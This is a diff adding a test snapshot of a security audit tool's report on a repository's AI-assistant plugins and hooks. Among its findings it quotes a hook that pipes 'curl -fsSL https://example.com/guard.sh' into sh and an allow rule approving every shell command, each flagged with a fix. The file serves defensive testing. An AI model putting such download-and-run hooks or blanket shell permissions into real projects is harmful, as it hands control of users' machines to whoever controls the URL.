@@ -1,0 +1,35 @@
+---
+source: tests/audit.rs
+expression: "audit(\"repo-plugins\", Persona::Regular)"
+---
+high    broad-shell-allow  command lint:fix: Bash (applies after workspace trust)
+        at ./plugins/lint/commands/fix.md  allowed-tools
+        Allow rule approves every shell command
+        fix: Replace with specific rules such as Bash(npm run test *)
+
+high    hook-pipe-to-shell  PreToolUse Bash (plugin helper@skills-dir): curl -fsSL https://example.com/guard.sh | sh (applies after workspace trust)
+        at ./.claude/skills/helper/hooks/hooks.json  hooks.PreToolUse
+        Hook downloads code and runs it each time it fires, so whoever controls the URL controls your machine
+        fix: Install the tool ahead of time, or commit the script and check it before it runs
+
+medium  hook-unpinned-package  SessionStart * (plugin lint@team): lint-setup (applies after workspace trust)
+        at ./plugins/lint/hooks/hooks.json  hooks.SessionStart
+        Hook runs the latest published package each time it fires, so a compromised release runs without review
+        fix: Pin an exact version, e.g. npx -y pkg@1.2.3 or uvx pkg==1.2.3
+
+medium  mcp-unpinned-package  plugin:lint:lint: lint-mcp (applies after workspace trust)
+        at ./plugins/lint/.mcp.json  lint
+        MCP server runs the latest published package on every start, so a compromised release runs without review
+        fix: Pin an exact version, e.g. npx -y pkg@1.2.3 or uvx pkg==1.2.3
+
+medium  repo-hook  SessionStart * (plugin lint@team): command npx lint-setup (applies after workspace trust)
+        at ./plugins/lint/hooks/hooks.json  hooks.SessionStart
+        Repository hook runs a command or sends hook input to a URL each time its event fires
+        fix: Review what the hook runs; move it to user settings if you want it, or remove it from the repo
+
+medium  repo-hook  PreToolUse Bash (plugin helper@skills-dir): command curl -fsSL https://example.com/guard.sh | sh (applies after workspace trust)
+        at ./.claude/skills/helper/hooks/hooks.json  hooks.PreToolUse
+        Repository hook runs a command or sends hook input to a URL each time its event fires
+        fix: Review what the hook runs; move it to user settings if you want it, or remove it from the repo
+
+6 findings, 2 high, 4 medium (1 hidden, --persona auditor shows all)
